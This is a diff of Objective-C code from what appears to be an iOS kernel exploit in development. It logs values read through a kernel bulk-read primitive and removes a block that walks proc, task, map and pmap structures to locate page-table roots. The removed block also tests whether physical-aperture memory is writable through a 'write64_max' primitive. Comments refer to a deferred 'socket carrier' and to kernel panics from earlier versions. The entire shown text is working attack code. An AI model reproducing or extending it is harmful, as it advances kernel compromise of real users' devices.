@@ -4610,11 +4610,18 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         }
         memcpy(destination, (const uint8_t *)words + sourceOffset, amount);
         ++_bulkReadWindowCount;
+        // v72: log the first 8 bytes of the read value for diagnostics.
+        uint64_t peekValue = 0;
+        if (amount >= 8) {
+            memcpy(&peekValue, (const uint8_t *)words + sourceOffset, 8);
+        } else {
+            memcpy(&peekValue, (const uint8_t *)words + sourceOffset, amount);
+        }
         [self emit:[NSString stringWithFormat:
-            @"KBULK WINDOW index=%lu source=%@ offset=0x%lx size=0x%lx retarget=%d",
+            @"KBULK WINDOW index=%lu source=%@ offset=0x%lx size=0x%lx retarget=%d value=%@",
             (unsigned long)_bulkReadWindowCount, Hex64(windowStart),
             (unsigned long)sourceOffset, (unsigned long)amount,
-            didRetarget]];
+            didRetarget, Hex64(peekValue)]];
         destination += amount;
         cursor += amount;
         remaining -= amount;
@@ -5270,67 +5277,24 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             [self emit:[NSString stringWithFormat:
                 @"HASH_PROC selfProc=%@", Hex64(selfProc)]];
 
-            // --- Continue in SAME session: pmap walk + aperture test ---
-            // v50: ack-free begin = 2 write64_max + H18 redirect deferred
-            // to first non-monotonic retarget.
-            // Total: 2 begin + 8 redirect + 4 hash + 5 pmap + 1 aperture = 20 ops.
-            uint64_t procRO = 0, task = 0, map = 0, pmap = 0;
-            uint64_t rootVA = 0, rootPA = 0;
-            if (!readPointer(selfProc + 0x18, &procRO,
-                             @"process read-only data") ||
-                !readPointer(procRO + 0x8, &task, @"app task") ||
-                !readPointer(task + 0x28, &map, @"app map") ||
-                !readPointer(map + 0x58, &pmap, @"app pmap") ||
-                !readWord(pmap, &rootVA, @"app page-table root") ||
-                !readWord(pmap + 8, &rootPA,
-                          @"app physical page-table root")) break;
-            rootVA = SocketPreflightPointer(rootVA);
-            [self emit:[NSString stringWithFormat:
-                @"PMAP procRO=%@ task=%@ map=%@ pmap=%@ rootVA=%@ rootPA=%@",
-                Hex64(procRO), Hex64(task), Hex64(map),
-                Hex64(pmap), Hex64(rootVA), Hex64(rootPA)]];
-            if (!IsSocketPreflightPointer(rootVA) || !rootPA ||
-                (rootVA & pageMask) != (rootPA & pageMask)) {
-                failure = @"app page-table root has an invalid aperture offset";
-                break;
-            }
-            int64_t physToVirtDelta = (int64_t)(rootVA - rootPA);
-            [self emit:[NSString stringWithFormat:
-                @"PHYSMAP_DELTA physToVirtDelta=%@ rootVA=%@ rootPA=%@",
-                Hex64((uint64_t)physToVirtDelta),
-                Hex64(rootVA), Hex64(rootPA)]];
+            // v72: pmap walk + aperture test SKIPPED — their only consumers
+            // are the socket carrier (#if 0) and APERTURE_WRITE_TEST which
+            // is write64_max(rootVA, 0) = no-op.  The 6 retargets through
+            // proc_ro→task→map→pmap→rootVA→rootPA caused a kernel panic
+            // in v70 (the read targets a live kernel address via
+            // host_statistics; an unmapped page kills the device).
+            // Re-enable once the socket carrier is live.
 
-            // CRITICAL TEST: can H18 ANE write to physmap addresses?
+            // ===== PROBE COMPLETE =====
             [self emit:[NSString stringWithFormat:
-                @"APERTURE_WRITE_TEST addr=%@ (noop kmax val=0)",
-                Hex64(rootVA)]];
-            {
-                NSError *apTestErr = nil;
-                BOOL apTestOK = [self write64MaxAtAddress:rootVA
-                                                    value:0
-                                                    error:&apTestErr];
-                [self emit:[NSString stringWithFormat:
-                    @"APERTURE_WRITE_TEST result=%d err=%@",
-                    apTestOK ? 1 : 0,
-                    apTestErr.localizedDescription ?: @"none"]];
-                if (!apTestOK) {
-                    failure = @"physical aperture is not ANE-writable on H18";
-                    break;
-                }
-            }
-            [self emit:@"APERTURE_WRITABLE physmap confirmed ANE-writable"];
-
-            // ===== PROBE MODE =====
-            [self emit:[NSString stringWithFormat:
-                @"APERTURE_PROBE_PASS physToVirtDelta=%@ selfProc=%@ pmap=%@",
-                Hex64((uint64_t)physToVirtDelta), Hex64(selfProc),
-                Hex64(pmap)]];
+                @"PROBE_COMPLETE selfProc=%@ (pmap walk deferred)",
+                Hex64(selfProc)]];
             if (bulkActive) {
                 NSError *endErr = nil;
                 [self endBulkReadSessionWithError:&endErr];
                 bulkActive = NO;
             }
-            failure = @"PROBE_COMPLETE: aperture writable, socket carrier deferred";
+            failure = @"PROBE_COMPLETE: hash walk passed, pmap walk deferred";
             break;
 
 #if 0 // Socket carrier — deferred until aperture is proven writable
